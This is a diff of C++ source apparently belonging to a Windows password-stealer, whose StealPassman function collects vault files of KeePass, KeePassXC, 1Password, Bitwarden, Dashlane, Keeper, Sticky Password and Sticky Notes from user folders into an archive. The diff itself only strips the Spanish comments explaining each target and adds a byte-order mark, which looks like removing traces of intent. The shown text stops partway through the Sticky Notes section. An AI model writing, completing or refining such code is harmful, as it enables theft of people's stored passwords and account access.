@@ -1,4 +1,4 @@
-#include "passman.h"
+﻿#include "passman.h"
 #include "../utils/str.h"
 #include <windows.h>
 #include <filesystem>
@@ -109,7 +109,7 @@ static void PAddFile(PCtx& c, const std::string& full, const std::string& rel, c
     PAddBuf(c, rel, (const uint8_t*)b.data(), b.size(), tag, full);
 }
 
-// Barre un dir (no recursivo salvo flag) copiando por extension
+
 static void PDir(PCtx& c, const std::string& dir, const std::string& zipPre,
                  bool recursive, int maxFiles, const char** exts, int nexts,
                  const std::string& tag) {
@@ -163,7 +163,7 @@ static void PDir(PCtx& c, const std::string& dir, const std::string& zipPre,
     }
 }
 
-// Busca *.kdbx / *.kdb solo en nivel superior de un dir (Desktop/Documents/Downloads)
+
 static void PSweepKeys(PCtx& c, const std::string& dir) {
     if (!PIsDir(dir)) return;
     std::error_code ec;
@@ -192,7 +192,7 @@ PassmanOut StealPassman() {
         std::string local = PEnv(L"LOCALAPPDATA");
         static const char* kDb[] = {".kdbx", ".kdb", ".json", ".db", ".sqlite", ".vault", ".opvault", ".config", ".xml", ".dat"};
 
-        // KeePass: barrido + config
+
         if (!home.empty()) {
             PSweepKeys(c, home + "\\Desktop");
             PSweepKeys(c, home + "\\Documents");
@@ -204,7 +204,7 @@ PassmanOut StealPassman() {
             PDir(c, appdata + "\\KeePassXC", "Vaults/KeePassXC", false, 8, kDb, 10, "KeePassXC");
         }
 
-        // 1Password (desktop v8: sqlite + config)
+
         if (!local.empty()) {
             PDir(c, local + "\\1Password\\data", "Vaults/1Password", false, 12, kDb, 10, "1Password");
             PDir(c, local + "\\1Password", "Vaults/1Password", false, 8, kDb, 10, "1Password");
@@ -213,7 +213,7 @@ PassmanOut StealPassman() {
             PDir(c, appdata + "\\1Password", "Vaults/1Password-App", false, 8, kDb, 10, "1Password");
         }
 
-        // Bitwarden desktop (data.json = vault cifrado, igual vale)
+
         if (!appdata.empty()) {
             PAddFile(c, appdata + "\\Bitwarden\\data.json", "Vaults/Bitwarden/data.json", "Bitwarden");
             PDir(c, appdata + "\\Bitwarden", "Vaults/Bitwarden", false, 8, kDb, 10, "Bitwarden");
@@ -222,7 +222,7 @@ PassmanOut StealPassman() {
             PDir(c, local + "\\Bitwarden", "Vaults/Bitwarden-Local", false, 8, kDb, 10, "Bitwarden");
         }
 
-        // Otros gestores (best effort)
+
         if (!appdata.empty()) {
             PDir(c, appdata + "\\Dashlane", "Vaults/Dashlane", false, 8, kDb, 10, "Dashlane");
             PDir(c, appdata + "\\Keeper", "Vaults/Keeper", false, 8, kDb, 10, "Keeper");
@@ -232,7 +232,7 @@ PassmanOut StealPassman() {
             PDir(c, appdata + "\\Sticky Password", "Vaults/StickyPassword", false, 8, kDb, 10, "StickyPassword");
         }
 
-        // Sticky Notes (suele guardar passwords en claro en plum.sqlite)
+
         if (!local.empty()) {
             std::string pkgs = local + "\\Packages";
             if (PIsDir(pkgs)) {
